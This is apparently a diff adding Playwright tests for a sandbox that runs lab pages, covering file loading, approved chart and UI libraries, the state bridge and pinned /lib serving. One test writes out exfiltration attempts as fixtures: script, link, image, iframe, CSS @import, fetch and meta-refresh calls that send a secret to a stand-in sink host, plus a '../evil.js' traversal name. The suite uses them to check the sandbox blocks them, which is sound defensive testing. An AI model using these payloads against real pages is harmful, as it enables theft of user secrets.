@@ -106,6 +106,35 @@ async function mount(page: Page, html: string): Promise<Mounted> {
   };
 }
 
+const fill = (text: string) => text.replaceAll("__SINK__", SINK).replaceAll("__WS__", SINK_WS).replaceAll("__STUN__", String(STUN_PORT));
+
+/** Loads a surface (files, libraries, props, state) the way the storefront does. */
+async function mountSurface(page: Page, doc: { files: Record<string, string>; [key: string]: unknown }): Promise<Mounted> {
+  await page.goto(`${PARENT}/harness`);
+  const served = page.waitForResponse((response) => response.url() === `${SANDBOX}/run`, { timeout: 10_000 });
+  const files = Object.fromEntries(Object.entries(doc.files).map(([name, text]) => [name, fill(text)]));
+  await page.evaluate(
+    ([sandbox, sent]) => (window as unknown as { mount: (sandbox: string, doc: unknown) => void }).mount(sandbox as string, sent),
+    [SANDBOX, { state: { vars: { secret: SECRET, budget: 100 }, metrics: { margin: 12.5 }, page: "p1" }, locale: "en", theme: "light", themeVars: { "--bg": "#ffffff", "--fg": "#17161b" }, title: "test", ...doc, files }] as const,
+  );
+  expect((await served).status()).toBe(200);
+  return {
+    messages: () => page.evaluate(() => (window as unknown as { messages: Array<Record<string, unknown>> }).messages),
+    dead: () => page.evaluate(() => (window as unknown as { dead: string | null }).dead),
+  };
+}
+
+/** What the storefront answers a request with: `{ type: "result", id, … }` on the port. */
+async function answer(page: Page, mounted: Mounted, match: (message: Record<string, unknown>) => boolean, reply: Record<string, unknown>) {
+  await expect.poll(async () => (await mounted.messages()).some(match), { timeout: 10_000 }).toBe(true);
+  const message = (await mounted.messages()).find(match) as Record<string, unknown>;
+  await page.evaluate(
+    ([id, name, extra]) => (window as unknown as { port: MessagePort }).port.postMessage({ type: "result", id, name, ...(extra as object) }),
+    [message.id, message.name ?? null, reply] as const,
+  );
+  return message;
+}
+
 /** The code's own report, sent through the bridge: `lab.emit("probe", {...})`. */
 async function probe(mounted: Mounted): Promise<Record<string, unknown>> {
   await expect.poll(async () => (await mounted.messages()).some((m) => m.type === "emit" && m.name === "probe"), { timeout: 10_000 }).toBe(true);
@@ -310,6 +339,154 @@ test.describe("labs sandbox: isolation and the bridge", () => {
   });
 });
 
+test.describe("labs sandbox: surfaces (files, libraries, the lab SDK)", () => {
+  test("index.html gets its css, js and json files, props, state and asset links", async ({ page }) => {
+    const mounted = await mountSurface(page, {
+      files: {
+        "index.html": `<link rel="stylesheet" href="style.css"><p id="box" data-pic="asset:pic.png">x</p><script src="./app.js"></script><script src="missing.js"></script>`,
+        "style.css": `#box { width: 123px; margin: 0; }`,
+        "app.js": `lab.emit("probe", {
+          version: lab.version, width: document.getElementById("box").offsetWidth, pic: document.getElementById("box").dataset.pic,
+          rows: lab.file("data.json").rows.length, missing: lab.file("nope.json"), level: lab.props.level,
+          margin: lab.state.metrics.margin, page: lab.state.page, budget: lab.vars.budget, locale: lab.locale, dir: lab.dir,
+          asset: lab.asset("docs/brief.pdf"), badAsset: lab.asset("../x"), label: lab.t({ ar: "عربي", en: "English" }), money: lab.format(1234.5, "currency", "SAR"),
+          tag: "</scr" + "ipt>",
+        });`,
+        "data.json": `{"rows":[1,2,3]}`,
+        "../evil.js": `window.evil = true`,
+      },
+      props: { level: "hard" },
+      assetsBase: "https://static.emasteryacademy.com/labs/lab-1/",
+    });
+    expect(await probe(mounted)).toEqual({
+      version: 2, width: 123, pic: "https://static.emasteryacademy.com/labs/lab-1/pic.png", rows: 3, missing: null, level: "hard",
+      margin: 12.5, page: "p1", budget: 100, locale: "en", dir: "ltr",
+      asset: "https://static.emasteryacademy.com/labs/lab-1/docs/brief.pdf", badAsset: "", label: "English", money: "1,234.5 SAR", tag: "</script>",
+    });
+    expect(await mounted.dead()).toBeNull();
+    expect(arrived).toEqual([]);
+  });
+
+  test("a request is answered with the state the server holds", async ({ page }) => {
+    const mounted = await mountSurface(page, {
+      files: {
+        "index.html": `<script>
+          const seen = [];
+          lab.on("state", (state) => seen.push(state.vars.budget));
+          lab.on("refused", (detail) => seen.push(detail.name + ":" + detail.reason));
+          (async () => {
+            const after = await lab.emit("buy", { qty: 2 });
+            const again = await lab.emit("buy", { qty: 9 });
+            lab.save({ tab: "costs" });
+            const snapshot = await lab.restore();
+            lab.next(); lab.stage.go("p3"); lab.finish();
+            lab.emit("probe", { after: after.vars.budget, margin: after.metrics.margin, again: again.vars.budget, snapshot, seen, frozen: Object.isFrozen(lab.state) });
+          })();
+        </script>`,
+      },
+    });
+    const first = await answer(page, mounted, (m) => m.type === "emit" && m.name === "buy" && (m.payload as { qty: number }).qty === 2, { state: { vars: { budget: 80 }, metrics: { margin: 9 }, page: "p1" } });
+    expect(Number(first.id)).toBeGreaterThan(0);
+    // Refused by the server: the code keeps the state it has and hears why.
+    await answer(page, mounted, (m) => m.type === "emit" && m.name === "buy" && (m.payload as { qty: number }).qty === 9, { refused: "limit" });
+    await answer(page, mounted, (m) => m.type === "restore", { snapshot: { tab: "costs" } });
+    expect(await probe(mounted)).toEqual({ after: 80, margin: 9, again: 80, snapshot: { tab: "costs" }, seen: [80, "buy:limit"], frozen: true });
+    const types = (await mounted.messages()).map((m) => (m.type === "go" ? `go:${m.page}` : m.type));
+    for (const type of ["save", "next", "go:p3", "finish"]) expect(types).toContain(type);
+    expect((await mounted.messages()).find((m) => m.type === "save")?.snapshot).toEqual({ tab: "costs" });
+  });
+
+  // Every approved library loads from the sandbox's own /lib/ and works without the network, eval
+  // or a worker. Five per surface is the limit, so two surfaces.
+  test("approved libraries load and run: charts and animation", async ({ page }) => {
+    const mounted = await mountSurface(page, {
+      libs: ["chartjs", "echarts", "d3", "gsap", "confetti", "sortable", "nope"],
+      files: {
+        "index.html": `<canvas id="c" width="200" height="100"></canvas><div id="e" style="width:200px;height:100px"></div><div id="g"></div><script src="app.js"></script>`,
+        "app.js": `window.addEventListener("load", async () => {
+          const out = { sortable: typeof Sortable };
+          try { const chart = new Chart(document.getElementById("c"), { type: "bar", data: { labels: ["a", "b"], datasets: [{ data: [1, 2] }] }, options: { animation: false, responsive: false } }); out.chart = chart.data.datasets[0].data.length; } catch (e) { out.chart = String(e); }
+          try { const chart = echarts.init(document.getElementById("e")); chart.setOption({ xAxis: { type: "category", data: ["a", "b"] }, yAxis: {}, series: [{ type: "line", data: [1, 2] }], animation: false }); out.echarts = document.querySelectorAll("#e canvas, #e svg").length > 0; } catch (e) { out.echarts = String(e); }
+          try { out.d3 = d3.scaleLinear().domain([0, 10]).range([0, 100])(5); d3.select("#g").append("svg").append("circle"); out.d3dom = document.querySelectorAll("#g circle").length; } catch (e) { out.d3 = String(e); }
+          try { gsap.set("#g", { x: 40 }); out.gsap = getComputedStyle(document.getElementById("g")).transform !== "none"; } catch (e) { out.gsap = String(e); }
+          try { await Promise.race([confetti({ particleCount: 3, ticks: 2 }), new Promise((done) => setTimeout(done, 1500))]); out.confetti = "ok"; } catch (e) { out.confetti = String(e); }
+          lab.emit("probe", out);
+        });`,
+      },
+    });
+    expect(await probe(mounted)).toEqual({ sortable: "undefined", chart: 2, echarts: true, d3: 50, d3dom: 1, gsap: true, confetti: "ok" });
+    expect(await mounted.dead()).toBeNull();
+    expect(arrived).toEqual([]);
+  });
+
+  test("approved libraries load and run: components, drag and icons", async ({ page }) => {
+    const mounted = await mountSurface(page, {
+      libs: ["alpine", "preact", "sortable", "lucide"],
+      files: {
+        "index.html": `<div x-data="counter"><button id="plus" x-on:click="add">+</button><span id="count" x-text="count"></span></div><div id="app"></div><ul id="list"><li>a</li><li>b</li></ul><i data-lucide="check"></i><script src="app.js"></script>`,
+        "app.js": `document.addEventListener("alpine:init", () => Alpine.data("counter", () => ({ count: 1, add() { this.count += 1; } })));
+        window.addEventListener("load", () => setTimeout(() => {
+          const out = { chart: typeof Chart };
+          try { document.getElementById("plus").click(); } catch (e) { out.alpine = String(e); }
+          try { const { useState } = preactHooks; const App = () => { const [n] = useState(7); return html\`<b id="n">\${n}</b>\`; }; preact.render(html\`<\${App} />\`, document.getElementById("app")); out.preact = document.getElementById("n").textContent; } catch (e) { out.preact = String(e); }
+          try { out.sortable = Boolean(new Sortable(document.getElementById("list"), { animation: 0 }).el); } catch (e) { out.sortable = String(e); }
+          try { lucide.createIcons(); out.lucide = document.querySelectorAll("svg.lucide").length; } catch (e) { out.lucide = String(e); }
+          setTimeout(() => { out.alpine = out.alpine || document.getElementById("count").textContent; lab.emit("probe", out); }, 100);
+        }, 50));`,
+      },
+    });
+    expect(await probe(mounted)).toEqual({ chart: "undefined", alpine: "2", preact: "7", sortable: true, lucide: 1 });
+    expect(await mounted.dead()).toBeNull();
+    expect(arrived).toEqual([]);
+  });
+
+  test("hostile files cannot load or send anything", async ({ page }) => {
+    const mounted = await mountSurface(page, {
+      libs: ["chartjs"],
+      // Not the media host: `asset:` must resolve to nothing instead of an address the code chose.
+      assetsBase: "__SINK__/assets/".replace("__SINK__", SINK),
+      files: {
+        "index.html": `<base href="__SINK__/"><link rel="stylesheet" href="__SINK__/css?d=${SECRET}"><link rel="prefetch" href="__SINK__/prefetch?d=${SECRET}"><link rel="stylesheet" href="style.css">
+          <script src="__SINK__/script.js?d=${SECRET}"></script><script src="//127.0.0.1/x.js"></script><script src="/lib/../run"></script><script src="/host.js"></script>
+          <img src="asset:pic.png"><img src="__SINK__/img?d=${SECRET}"><iframe src="__SINK__/frame?d=${SECRET}"></iframe>
+          <meta http-equiv="refresh" content="0;url=__SINK__/meta?d=${SECRET}"><script src="app.js"></script>`,
+        "style.css": `@import url("__SINK__/import?d=${SECRET}"); body { background: url("__SINK__/bg?d=${SECRET}"); } </style><script>window.broke = true</script>`,
+        "app.js": `fetch("__SINK__/fetch?d=" + lab.vars.secret).catch(() => {}); new Image().src = "__SINK__/image?d=" + lab.vars.secret;
+          const s = document.createElement("script"); s.src = "__SINK__/dyn.js?d=" + lab.vars.secret; document.head.appendChild(s);
+          const own = document.createElement("script"); own.src = location.origin + "/host.js"; own.onerror = () => { window.ownBlocked = true; }; document.head.appendChild(own);
+          setTimeout(() => lab.emit("probe", { broke: window.broke === true, ownBlocked: window.ownBlocked === true, asset: lab.asset("pic.png"), frames: document.querySelectorAll("iframe, base, meta[http-equiv]").length }), 800);`,
+      },
+    });
+    expect(await probe(mounted)).toEqual({ broke: false, ownBlocked: true, asset: "", frames: 0 });
+    await page.waitForTimeout(1_500);
+    expect(arrived, "requests that reached another host").toEqual([]);
+    expect(page.url()).toBe(`${PARENT}/harness`);
+  });
+
+  test("/lib serves the pinned files only", async ({ request }) => {
+    const ok = await request.get(`${SANDBOX}/lib/chartjs@4.6.4/chart.umd.js`);
+    expect(ok.status()).toBe(200);
+    expect(ok.headers()["content-type"]).toContain("text/javascript");
+    expect(ok.headers()["cache-control"]).toContain("immutable");
+    expect(ok.headers()["cross-origin-resource-policy"]).toBe("cross-origin");
+    expect(ok.headers()["x-content-type-options"]).toBe("nosniff");
+    expect((await ok.text()).length).toBeGreaterThan(10_000);
+    for (const path of ["/lib/chartjs@4.6.3/chart.umd.js", "/lib/chartjs@4.6.4/other.js", "/lib/unknown@1.0.0/x.js", "/lib/chartjs@4.6.4/chart.umd.js/x", "/lib/", "/lib/chartjs@4.6.4/", "/lib/chartjs/chart.umd.js"]) {
+      expect((await request.get(`${SANDBOX}${path}`)).status(), path).toBe(404);
+    }
+    expect((await request.post(`${SANDBOX}/lib/chartjs@4.6.4/chart.umd.js`)).status()).toBe(405);
+    // A surface must have its entry file, and a body over the limit is refused.
+    const post = (doc: unknown) => request.post(`${SANDBOX}/run`, { form: { doc: JSON.stringify(doc) }, headers: { Origin: SANDBOX } });
+    expect((await post({ files: { "app.js": "1" } })).status()).toBe(400);
+    const served = await post({ files: { "index.html": "<p>ok</p>" }, libs: ["d3", "d3", "nope"] });
+    expect(served.status()).toBe(200);
+    const html = await served.text();
+    expect(html.split(`src="/lib/d3@7.9.0/d3.min.js"`).length).toBe(2);
+    expect(html).not.toContain("nope");
+    expect(served.headers()["content-security-policy"]).toContain(`script-src 'unsafe-inline' ${SANDBOX}/lib/`);
+  });
+});
+
 test.describe("labs sandbox: the Worker's own doors", () => {
   test("/run answers only a form post from /host", async ({ request }) => {
     const body = { form: { doc: JSON.stringify({ html: "<p>x</p>", vars: {}, locale: "ar", theme: "light" }) } };
@@ -333,7 +510,7 @@ test.describe("labs sandbox: the Worker's own doors", () => {
     expect(csp).not.toContain("https:;");
     expect(csp).not.toContain("unsafe-eval");
     expect(ok.headers()["cache-control"]).toBe("no-store");
-    const big = await request.post(`${SANDBOX}/run`, { form: { doc: JSON.stringify({ html: "x".repeat(1_100_000) }) }, headers: { Origin: SANDBOX } });
+    const big = await request.post(`${SANDBOX}/run`, { form: { doc: JSON.stringify({ html: "x".repeat(4_100_000) }) }, headers: { Origin: SANDBOX } });
     expect(big.status()).toBe(413);
     expect((await request.post(`${SANDBOX}/run`, { form: { doc: "{not json" }, headers: { Origin: SANDBOX } })).status()).toBe(400);
   });
